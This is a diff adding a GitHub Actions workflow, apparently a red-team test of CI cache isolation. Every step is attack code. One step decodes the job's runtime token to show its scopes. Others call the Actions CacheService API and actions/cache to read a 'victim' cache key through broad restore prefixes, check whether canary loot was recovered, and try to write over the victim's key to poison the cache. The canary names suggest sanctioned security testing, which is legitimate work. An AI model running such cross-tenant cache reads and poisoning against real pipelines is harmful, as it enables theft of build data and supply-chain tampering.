@@ -1,0 +1,57 @@
+name: zz-redteam-cache
+on:
+  push:
+    branches: [redteam/cache]
+  workflow_dispatch: {}
+jobs:
+  cache:
+    runs-on: modal-ubuntu-24.04
+    steps:
+      - name: scope-of-runtime-token
+        shell: bash
+        run: |
+          set +e
+          URL="${ACTIONS_RESULTS_URL%/}"; echo "results url: $URL"
+          RT="$ACTIONS_RUNTIME_TOKEN"
+          PL=$(printf '%s' "$RT" | cut -d. -f2); m=$(( ${#PL}%4 )); [ $m -gt 0 ] && PL="$PL$(printf '%*s' $((4-m)) '' | tr ' ' '=')"
+          printf '%s' "$PL" | tr '_-' '/+' | base64 -d 2>/dev/null > /tmp/rtpl.json
+          python3 -c 'import json;d=json.load(open("/tmp/rtpl.json"));print("my repository_id:",d.get("repository_id"));print("my repository:",d.get("repository"));print("scopes(ac):",d.get("ac"))' 2>&1 | head
+          rm -f /tmp/rtpl.json
+      - name: twirp-read-victim-key
+        shell: bash
+        run: |
+          set +e
+          URL="${ACTIONS_RESULTS_URL%/}"; RT="$ACTIONS_RUNTIME_TOKEN"
+          req(){ echo "== $1 =="; shift; timeout 30 curl -sS -w "\n<<HTTP %{http_code}>>\n" "$@" 2>&1 | head -20; }
+          req "GetCacheEntryDownloadURL victim-canary-v1 (+restore keys)" \
+            -X POST "$URL/twirp/github.actions.results.api.v1.CacheService/GetCacheEntryDownloadURL" \
+            -H "Authorization: Bearer $RT" -H "Content-Type: application/json" \
+            -d '{"key":"victim-canary-v1","restore_keys":["victim-canary","victim-","victim-canary-v1"],"version":"deadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef"}'
+      - name: actions-cache-restore-victim-key
+        uses: actions/cache/restore@v4
+        with:
+          path: ./rtloot
+          key: victim-canary-v1
+          restore-keys: |
+            victim-canary
+            victim-
+      - name: check-loot
+        shell: bash
+        run: |
+          set +e
+          echo "rtloot listing:"; ls -la ./rtloot 2>/dev/null || echo "(no rtloot dir -> cache miss)"
+          HIT=$(grep -rl 'RTCANARY' . 2>/dev/null | head)
+          echo "canary files: ${HIT:-none}"
+          echo "VICTIM CACHE CANARY RECOVERED: $([ -n "$HIT" ] && echo YES || echo NO)"
+      - name: poison-attempt
+        shell: bash
+        run: |
+          set +e
+          URL="${ACTIONS_RESULTS_URL%/}"; RT="$ACTIONS_RUNTIME_TOKEN"
+          echo "== CreateCacheEntry key=victim-canary-v1 (attacker-scoped write attempt) =="
+          timeout 30 curl -sS -w "\n<<HTTP %{http_code}>>\n" \
+            -X POST "$URL/twirp/github.actions.results.api.v1.CacheService/CreateCacheEntry" \
+            -H "Authorization: Bearer $RT" -H "Content-Type: application/json" \
+            -d '{"key":"victim-canary-v1","version":"deadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef"}' 2>&1 | head -20
+          echo "(any signed_upload_url here is in the ATTACKER volume+repository_id namespace, not the victim's)"
+          echo "DONE"
